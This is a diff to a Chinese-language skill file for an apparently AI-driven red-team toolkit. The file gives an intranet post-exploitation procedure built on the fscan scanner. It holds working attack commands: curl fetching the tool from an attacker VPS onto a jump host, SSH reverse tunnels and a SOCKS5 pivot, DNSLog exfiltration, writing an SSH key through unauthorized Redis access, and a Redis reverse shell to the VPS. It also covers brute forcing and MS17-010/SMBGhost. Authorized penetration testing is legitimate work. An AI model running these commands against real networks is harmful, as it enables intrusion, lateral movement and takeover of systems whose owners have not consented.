@@ -3,8 +3,16 @@ name: fscan-intranet
 description: fscan v2.2.1 内网综合扫描：存活探测、端口/服务识别、28 类弱口令爆破、未授权访问与高危漏洞（MS17-010/SMBGhost）、Redis 利用与 SOCKS5 隧道
 whenToUse: 进入内网（跳板机/WebShell/socks5 隧道）后快速铺开资产面、找弱口令与未授权、把可达性变成可打点
 role: internal
+phase: post
 enabled: true
+caps: [fscan.scan]
+asserts:
+  - bin: fscan
 ---
+
+> **路径写法（v2）**：本机工具一律写 `{{bin:名字}}`，目录写 `{{dir:名字}}`，由 runner 从
+> `config.json` 解析；外置机（VPS/目标）的地址写 `{{REDTEAM_VPS_HOST}}` 这类令牌，由 `config.env` 注入。
+> 目标机上执行的路径（`/bin/sh`、`/etc/passwd`）保持原样，并在该行注明 `[target]`。
 
 # fscan（内网综合扫描与弱口令/漏洞）
 
@@ -27,7 +35,7 @@ enabled: true
 本机 : $DSH_HOME/redteam/toolkit/fscan/fscan          （v2.2.1，含本地插件）
        $DSH_HOME/redteam/toolkit/fscan/fscan_windows_x64.exe
        $DSH_HOME/redteam/toolkit/fscan/fscan_linux_arm64
-VPS  : http://<你的VPS_IP>:9100/fscan                     （技能 vps-reverse-shell 的载荷目录）
+VPS  : http://{{REDTEAM_VPS_HOST}}:9100/fscan                     （技能 vps-reverse-shell 的载荷目录）
 ```
 
 安装脚本只下载 linux/amd64 的 `fscan`。Windows 与 ARM 文件需自行补上；当前平台只用上面的主文件。
@@ -35,8 +43,8 @@ VPS  : http://<你的VPS_IP>:9100/fscan                     （技能 vps-revers
 **传到跳板机/目标**（内网扫描必须在能到达内网的位置执行）：
 
 ```bash
-# 跳板机上直接下载（VPS 起载荷服务：~/.dsh/redteam/toolkit/vps/vps.sh serve 9100）
-curl -o fscan http://<你的VPS_IP>:9100/fscan && chmod +x fscan
+# 跳板机上直接下载（VPS 起载荷服务：{{bin:vps}} serve 9100）
+curl -o fscan http://{{REDTEAM_VPS_HOST}}:9100/fscan && chmod +x fscan
 # 或从本机经 shells 上传
 ```
 
@@ -46,7 +54,7 @@ curl -o fscan http://<你的VPS_IP>:9100/fscan && chmod +x fscan
 2. **别打崩设备**：默认 `-t 600` 对老设备/工控很危险。内网先用 `-t 100 -time 3`，确认设备扛得住再加。
 3. **先无爆破再爆破**：第一轮 `-nobr -nopoc` 只做资产面；确认目标重要性和授权后，第二轮再放开。
 4. **避开蜜罐/IDS**：`-rate` 限速、`-maxpkts` 限量；管理员可能在看着。
-5. **DNSLog 外带**：`-dns -domain <你的dnslog域名>`，别用公共 DNSLog 传敏感数据。
+5. **DNSLog 外带**：`-dns -domain {{DNSLOG_HOST}}`，别用公共 DNSLog 传敏感数据。
 
 ## 标准作业流程（SOP）
 
@@ -158,17 +166,17 @@ ip a; ip route
 
 ```bash
 ./fscan -start-socks5 1080      # 跳板机:1080 变成 SOCKS5
-# VPS 上反向隧道：ssh -R 9200:127.0.0.1:1080 ubuntu@<你的VPS_IP>
-# 本机：ssh -L 1080:127.0.0.1:9200 ubuntu@<你的VPS_IP>
+# VPS 上反向隧道：ssh -R 9200:127.0.0.1:1080 ubuntu@{{REDTEAM_VPS_HOST}}
+# 本机：ssh -L 1080:127.0.0.1:9200 ubuntu@{{REDTEAM_VPS_HOST}}
 # 之后所有工具都能 -socks5 127.0.0.1:1080
 ```
 
 ### 3. 拿 Redis 直接要权限
 
 ```bash
-./fscan -h 10.0.0.5 -p 6379 -m redis -rf ~/.ssh/id_rsa.pub     # 写公钥 → ssh 上去
+./fscan -h 10.0.0.5 -p 6379 -m redis -rf {{REDTEAM_SSH_PUBKEY}}     # 写公钥 → ssh 上去
 ./fscan -h 10.0.0.5 -p 6379 -rs                                  # Redis Shell
-./fscan -h 10.0.0.5 -p 6379 -rsh <你的VPS_IP>:9000              # 反弹到 VPS 监听
+./fscan -h 10.0.0.5 -p 6379 -rsh {{REDTEAM_VPS_HOST}}:9000              # 反弹到 VPS 监听
 ```
 
 ### 4. 落到服务器上之后
